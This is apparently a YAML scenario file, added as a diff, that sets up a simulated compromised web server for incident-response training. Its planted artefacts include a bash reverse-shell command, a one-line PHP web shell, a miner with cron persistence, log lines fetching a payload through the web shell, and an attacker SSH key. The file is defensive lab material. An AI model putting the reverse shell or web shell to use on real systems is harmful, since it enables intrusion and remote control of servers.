@@ -1,0 +1,53 @@
+id: ir-lab
+title: Compromised Web Server
+description: A web server flagged by the EDR for suspicious outbound traffic. Triage it without destroying evidence.
+hostname: web02
+user: responder
+home: /home/responder
+motd: "IR lab: this host is suspected compromised. Collect evidence before you change anything."
+processes:
+  - { pid: 1, user: root, cmd: /sbin/init }
+  - { pid: 640, user: root, cmd: /usr/sbin/sshd -D }
+  - { pid: 702, user: www-data, cmd: "nginx: worker process" }
+  - { pid: 3121, user: www-data, cmd: /tmp/.cache/kworkerd -o pool.minexmr.example:4444 }
+  - { pid: 3150, user: www-data, cmd: "sh -c bash -i >& /dev/tcp/203.0.113.45/4444 0>&1" }
+  - { pid: 3300, user: responder, cmd: -bash }
+files:
+  /home/responder/alert.txt: |
+    EDR alert 2026-03-14 03:12 UTC: high CPU + outbound connection from web02 to 203.0.113.45:4444
+  /tmp/.cache/kworkerd:
+    content: "ELF (lab stand-in) xmrig miner build, config pool=pool.minexmr.example"
+    owner: www-data
+    mode: "755"
+    meta: { filetype: "ELF 64-bit LSB executable, x86-64, statically linked" }
+  /var/spool/cron/crontabs/www-data:
+    content: |
+      */5 * * * * /tmp/.cache/kworkerd -o pool.minexmr.example:4444 >/dev/null 2>&1
+    owner: www-data
+  /etc/crontab: |
+    SHELL=/bin/sh
+    17 * * * * root cd / && run-parts --report /etc/cron.hourly
+  /var/www/html/uploads/avatar.php:
+    content: |
+      <?php if(isset($_GET['c'])){ system($_GET['c']); } ?>
+    owner: www-data
+  /var/www/html/index.php: "<?php echo 'Shop home'; ?>\n"
+  /var/log/nginx/access.log: |
+    203.0.113.45 - - [14/Mar/2026:02:58:10 +0000] "POST /upload.php HTTP/1.1" 200 41 "-" "curl/8.4"
+    203.0.113.45 - - [14/Mar/2026:02:58:30 +0000] "GET /uploads/avatar.php?c=id HTTP/1.1" 200 54 "-" "curl/8.4"
+    203.0.113.45 - - [14/Mar/2026:03:01:02 +0000] "GET /uploads/avatar.php?c=wget%20http://203.0.113.45/k%20-O%20/tmp/.cache/kworkerd HTTP/1.1" 200 0 "-" "curl/8.4"
+    203.0.113.45 - - [14/Mar/2026:03:02:44 +0000] "GET /uploads/avatar.php?c=crontab%20-l HTTP/1.1" 200 0 "-" "curl/8.4"
+    10.10.0.21 - - [14/Mar/2026:03:05:00 +0000] "GET / HTTP/1.1" 200 812 "-" "Mozilla/5.0"
+  /home/www-data/.ssh/authorized_keys:
+    content: "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIattackerkeyplaceholder kali@attacker\n"
+    owner: www-data
+network:
+  interfaces:
+    - { name: eth0, ip: 10.10.0.22/24 }
+  gateway: 10.10.0.1
+  listening:
+    - { proto: tcp, port: 22, process: sshd }
+    - { proto: tcp, port: 80, process: nginx }
+    - { proto: tcp, port: 31337, process: kworkerd }
+  hosts:
+    203.0.113.45: { name: unknown, alive: true, ports: [4444] }
